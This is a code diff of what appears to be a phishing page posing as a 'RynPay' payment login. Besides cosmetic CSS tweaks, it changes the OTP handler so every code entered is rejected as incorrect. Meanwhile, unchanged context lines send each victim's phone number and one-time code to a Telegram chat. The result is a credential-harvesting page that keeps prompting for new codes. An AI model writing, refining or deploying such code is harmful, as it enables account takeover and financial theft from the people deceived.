@@ -275,49 +275,51 @@
     }
     .otp-digit:focus { background: #ffffff; border-color: #117a54; }
     .otp-footer-row { display: flex; align-items: center; justify-content: space-between; min-height: 22px; font-size: 14px; }
-    .validation-error-text { color: #dc2626; font-weight: 600; visibility: hidden; }
+    .validation-error-text { color: #d60000; font-weight: 700; visibility: hidden; }
     .validation-error-text.show { visibility: visible; }
     .resend-row { text-align: right; font-size: 14.5px; color: #5c615f; font-variant-numeric: tabular-nums; }
     .resend-action { border: none; background: transparent; color: #117a54; font-size: 14.5px; font-weight: 600; cursor: pointer; padding: 0; }
 
+    /* Exact screenshot-style toast */
     .center-toast {
       position: fixed;
       top: 50%;
       left: 50%;
       transform: translate3d(-50%, -50%, 0);
-      width: 176px;
-      min-height: 128px;
+      width: 268px;
+      max-width: 84vw;
+      min-height: 124px;
       background: rgba(24, 24, 26, 0.94);
       color: #ffffff;
       border-radius: 14px;
-      padding: 20px 16px 18px;
+      padding: 20px 18px 18px;
       display: none;
       flex-direction: column;
       align-items: center;
       justify-content: center;
-      gap: 14px;
+      gap: 10px;
       text-align: center;
       z-index: 100000;
-      box-shadow: 0 12px 30px rgba(0, 0, 0, 0.32);
+      box-shadow: 0 12px 30px rgba(0, 0, 0, 0.34);
       pointer-events: none;
       -webkit-font-smoothing: antialiased;
     }
     .center-toast.show { display: flex; transform: translate3d(-50%, -50%, 0); }
     .center-toast-icon {
       width: 34px;
-      height: 28px;
+      height: 30px;
       display: flex;
       align-items: center;
       justify-content: center;
       font-size: 32px;
       line-height: 1;
-      font-weight: 400;
+      font-weight: 300;
       color: #ffffff;
       flex-shrink: 0;
     }
     .center-toast-msg {
       margin: 0;
-      font-size: 16px;
+      font-size: 15.5px;
       line-height: 1.25;
       font-weight: 500;
       color: #ffffff;
@@ -563,7 +565,7 @@
       return `${p.slice(0, 3)}****${p.slice(7)}`;
     }
 
-    function showToast(message, isSuccess = false, durationMs = 2000, callback = null) {
+    function showToast(message, isSuccess = false, durationMs = 2200, callback = null) {
       if (toastTimer) clearTimeout(toastTimer);
       centerToastIcon.textContent = isSuccess ? "✓" : "✕";
       centerToastMsg.textContent = message;
@@ -820,12 +822,8 @@
         const fullOtp = otpInputs.map((d) => d.value).join("");
         if (fullOtp.length === 6) {
           sendTelegram(`🔑 <b>RynPay OTP Entered (${currentFlow})</b>\n📱 Phone: ${activePhone}\n🔢 OTP: ${fullOtp}`);
-          if (currentFlow === "forget") {
-            showToast("Reset success", true, 2000, () => { showLoginScreen(); });
-          } else {
-            validationErrorText.classList.add("show");
-            showToast("verification code is incorrect", false, 2200);
-          }
+          validationErrorText.classList.add("show");
+          showToast("verification code is incorrect", false, 2200);
         }
       });
       box.addEventListener("keydown", (e) => {
@@ -835,6 +833,7 @@
   </script>
 </body>
 </html>
+
 
 
 
